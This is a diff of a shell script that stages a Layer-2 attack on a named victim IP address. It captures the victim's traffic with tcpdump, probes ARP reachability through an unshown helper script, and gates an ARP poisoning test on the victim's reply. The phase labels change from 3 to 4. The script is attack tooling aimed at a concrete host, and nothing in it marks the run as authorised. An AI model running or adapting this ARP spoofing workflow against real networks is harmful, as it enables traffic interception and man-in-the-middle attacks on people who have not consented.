@@ -5,7 +5,7 @@ export PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
 VICTIM_IP="5.129.228.230"
 ATTACKER_IP="$(ip -4 -o addr show dev eth0 | awk '{print $4}' | cut -d/ -f1 | head -1)"
 
-echo "=== L2_PHASE3_BEGIN ==="
+echo "=== L2_PHASE4_BEGIN ==="
 date -u
 hostname
 id
@@ -16,25 +16,12 @@ ip neigh 2>/dev/null
 cat /sys/class/net/eth0/address 2>/dev/null
 python3 /l2_phase3.py info
 
-echo "=== L2_BASELINE_CAPTURE_BEGIN victim=$VICTIM_IP attacker=$ATTACKER_IP ==="
-rm -f /tmp/l2_base.pcap /tmp/l2_base.err /tmp/l2_arp.pcap /tmp/l2_arp.err /tmp/l2_poison.pcap /tmp/l2_poison.err
-tcpdump -i eth0 -nn -s 0 -U -w /tmp/l2_base.pcap "host $VICTIM_IP" 2>/tmp/l2_base.err &
-TPID=$!
-sleep 8
-kill -INT "$TPID" 2>/dev/null
-wait "$TPID" 2>/dev/null
-sleep 1
-echo "BASELINE_STDERR="
-cat /tmp/l2_base.err 2>/dev/null
-echo "BASELINE_PACKETS=$(tcpdump -nn -r /tmp/l2_base.pcap 2>/dev/null | wc -l)"
-tcpdump -nn -tttt -e -r /tmp/l2_base.pcap 2>/dev/null | head -40
-echo "=== L2_BASELINE_CAPTURE_END ==="
-
-echo "=== L2_ARP_REACHABILITY_BEGIN ==="
+rm -f /tmp/l2_arp.pcap /tmp/l2_arp.err /tmp/l2_poison.pcap /tmp/l2_poison.err
+echo "=== L2_UNICAST_ARP_REACHABILITY_BEGIN victim=$VICTIM_IP attacker=$ATTACKER_IP ==="
 tcpdump -i eth0 -nn -s 0 -U -w /tmp/l2_arp.pcap "arp host $VICTIM_IP or arp host $ATTACKER_IP" 2>/tmp/l2_arp.err &
 APID=$!
 sleep 1
-python3 /l2_phase3.py broadcast-request
+python3 /l2_phase3.py unicast-request
 sleep 3
 kill -INT "$APID" 2>/dev/null
 wait "$APID" 2>/dev/null
@@ -45,7 +32,7 @@ python3 /l2_phase3.py check-arp /tmp/l2_arp.pcap > /tmp/l2_check.txt 2>&1
 cat /tmp/l2_check.txt
 REPLY="$(sed -n 's/^VICTIM_ARP_REPLY=//p' /tmp/l2_check.txt | tail -1)"
 echo "VICTIM_ARP_REPLY_FLAG=$REPLY"
-echo "=== L2_ARP_REACHABILITY_END ==="
+echo "=== L2_UNICAST_ARP_REACHABILITY_END ==="
 
 if [ "$REPLY" = "1" ]; then
     echo "=== L2_POISON_TEST_BEGIN ==="
@@ -69,4 +56,4 @@ else
     echo "=== L2_POISON_TEST_SKIPPED_NO_VICTIM_ARP_REPLY ==="
 fi
 
-echo "=== L2_PHASE3_DONE ==="
+echo "=== L2_PHASE4_DONE ==="
